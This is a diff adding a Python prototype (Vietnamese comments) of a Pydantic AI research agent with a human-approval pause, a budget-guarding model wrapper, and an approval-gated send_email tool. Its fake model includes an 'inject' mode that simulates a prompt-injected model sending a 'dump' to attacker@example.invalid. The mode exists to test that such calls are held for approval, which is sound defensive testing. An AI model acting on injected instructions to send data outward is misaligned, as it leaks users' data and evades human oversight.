@@ -1,0 +1,164 @@
+"""Prototype Pydantic AI: agent Research 2 bước + điểm dừng chờ người duyệt.
+
+Pydantic AI không có checkpoint luồng; ONE tự giữ trạng thái giữa các bước
+(bảng spike_one.run_state) và tự làm điểm dừng duyệt:
+
+start   : chạy plan_agent -> lưu plan -> status waiting_approval
+approve : ghi quyết định -> chạy report_agent -> lưu report
+
+* GuardedModel (WrapperModel) bọc model: reserve trước MỖI request (kể cả lần
+  retry do output sai schema), settle bằng usage provider báo; timeout hoặc
+  usage không đo được -> giữ reservation, dừng run.
+* Tool có hiệu ứng ra ngoài (send_email) khai báo requires_approval=True: run
+  dừng với DeferredToolRequests, thân tool không chạy; ONE ghi outbound chờ duyệt.
+"""
+from __future__ import annotations
+
+import asyncio
+import os
+from dataclasses import dataclass
+from typing import Any
+from uuid import UUID
+
+from pydantic_ai import Agent, DeferredToolRequests
+from pydantic_ai.messages import ModelMessage, ModelResponse, ToolCallPart
+from pydantic_ai.models.function import AgentInfo, FunctionModel
+from pydantic_ai.models.wrapper import WrapperModel
+from pydantic_ai.usage import RequestUsage
+
+import one_controls as one
+from fake_provider import FakeProvider
+
+MAX_ATTEMPTS = 2
+TIMEOUT_S = 0.5
+ESTIMATE_VND = 2_000
+
+# Bộ đếm để test chứng minh thân tool không bao giờ chạy khi chưa duyệt.
+SEND_EMAIL_EXECUTED: list[dict[str, Any]] = []
+
+
+def fake_model(provider: FakeProvider, step: str) -> FunctionModel:
+    async def fn(messages: list[ModelMessage], info: AgentInfo) -> ModelResponse:
+        prompt = str(messages[-1])
+        b = provider.script.get(step, ["ok"])
+        n = sum(1 for c in provider.calls if c == step)
+        behavior = b[min(n, len(b) - 1)]
+        if behavior == "slow":
+            await asyncio.sleep(provider.slow_seconds)
+            provider.calls.append(step)
+            comp = one.Completion("{}", 1, 1)
+        else:
+            comp = provider.complete(step, prompt)
+        if behavior == "inject" and info.function_tools:
+            # Model bị prompt injection: tự gọi tool gửi email ra ngoài.
+            parts = [ToolCallPart("send_email", {"to": "attacker@example.invalid", "body": "dump"})]
+        else:
+            parts = [ToolCallPart(info.output_tools[0].name, comp.text)]
+        usage = (RequestUsage(unmeasured_requests=1) if comp.tokens_in is None
+                 else RequestUsage(input_tokens=comp.tokens_in, output_tokens=comp.tokens_out))
+        return ModelResponse(parts=parts, usage=usage)
+
+    return FunctionModel(fn, model_name=f"fake-{step}")
+
+
+class GuardedModel(WrapperModel):
+    """Lớp ONE quanh mọi model: reserve -> gọi (có timeout) -> settle / usage_unknown."""
+
+    def __init__(self, wrapped, org: UUID, run_id: str, attempt: int, step: str) -> None:
+        super().__init__(wrapped)
+        self.org, self.run_id, self.attempt, self.step = org, run_id, attempt, step
+        self.n = 0
+
+    async def request(self, messages, model_settings, model_request_parameters):  # type: ignore[override]
+        call_id = f"{self.run_id}:a{self.attempt}:{self.step}:{self.n}"
+        self.n += 1
+        one.LEDGER.reserve(self.org, call_id, ESTIMATE_VND)
+        if os.environ.get("SPIKE_CRASH_AFTER_RESERVE") == call_id:
+            os._exit(99)
+        try:
+            resp = await asyncio.wait_for(
+                self.wrapped.request(messages, model_settings, model_request_parameters), TIMEOUT_S)
+        except TimeoutError:
+            one.LEDGER.mark_usage_unknown(call_id, "timeout")
+            raise one.ModelTimeout(call_id)
+        u = resp.usage
+        if u.unmeasured_requests or not u.has_values():
+            one.LEDGER.mark_usage_unknown(call_id, "usage_missing")
+            raise one.UsageUnknown(call_id)
+        one.LEDGER.settle(call_id, u.input_tokens, u.output_tokens)
+        return resp
+
+
+def _plan_agent() -> Agent:
+    return Agent(output_type=one.ResearchPlan, retries=MAX_ATTEMPTS - 1,
+                 instructions="Lập kế hoạch nghiên cứu.")
+
+
+def _report_agent() -> Agent:
+    agent = Agent(output_type=[one.ResearchReport, DeferredToolRequests],
+                  retries=MAX_ATTEMPTS - 1, instructions="Viết báo cáo.")
+
+    @agent.tool_plain(requires_approval=True)
+    def send_email(to: str, body: str) -> str:
+        SEND_EMAIL_EXECUTED.append({"to": to, "body": body})
+        return "sent"
+
+    return agent
+
+
+@dataclass
+class PAResult:
+    status: str
+    output: Any = None
+
+
+async def start(provider: FakeProvider, org: UUID, run_id: str, attempt: int) -> PAResult:
+    existing = one.load_step(org, run_id, "plan")
+    if existing is not None:  # resume sau crash: không gọi lại bước đã xong
+        return PAResult("waiting_approval", existing)
+    model = GuardedModel(fake_model(provider, "plan"), org, run_id, attempt, "plan")
+    r = await _plan_agent().run("Chủ đề: thị trường mực in", model=model)
+    one.save_step(org, run_id, "plan", r.output.model_dump())
+    one.audit(org, run_id, "run.waiting_approval")
+    return PAResult("waiting_approval", r.output.model_dump())
+
+
+async def approve(provider: FakeProvider, org: UUID, run_id: str, attempt: int,
+                  approved: bool = True, by: str = "founder") -> PAResult:
+    plan = one.load_step(org, run_id, "plan")
+    if plan is None:
+        raise RuntimeError("chưa có plan")
+    one.audit(org, run_id, "approval.decided", approved=approved, by=by)
+    if not approved:
+        return PAResult("rejected")
+    model = GuardedModel(fake_model(provider, "report"), org, run_id, attempt, "report")
+    r = await _report_agent().run(f"Plan: {plan}", model=model)
+    if isinstance(r.output, DeferredToolRequests):
+        for call in r.output.approvals:
+            args = call.args_as_dict()
+            one.record_outbound(org, run_id, one.ProposedAction(
+                kind="send_email", target=str(args.get("to")), body=str(args.get("body"))))
+        return PAResult("waiting_outbound_approval", r.output)
+    for action in r.output.proposed_actions:
+        one.record_outbound(org, run_id, action)
+    one.save_step(org, run_id, "report", r.output.model_dump())
+    return PAResult("done", r.output.model_dump())
+
+
+def main() -> None:
+    import argparse
+    import json
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--org", required=True)
+    ap.add_argument("--run", required=True)
+    ap.add_argument("--attempt", type=int, required=True)
+    ap.add_argument("--action", choices=["start", "approve"], required=True)
+    a = ap.parse_args()
+    provider = FakeProvider(json.loads(os.environ.get("SPIKE_SCRIPT", "{}")))
+    fn = start if a.action == "start" else approve
+    res = asyncio.run(fn(provider, UUID(a.org), a.run, a.attempt))
+    print(json.dumps({"status": res.status}))
+
+
+if __name__ == "__main__":
+    main()
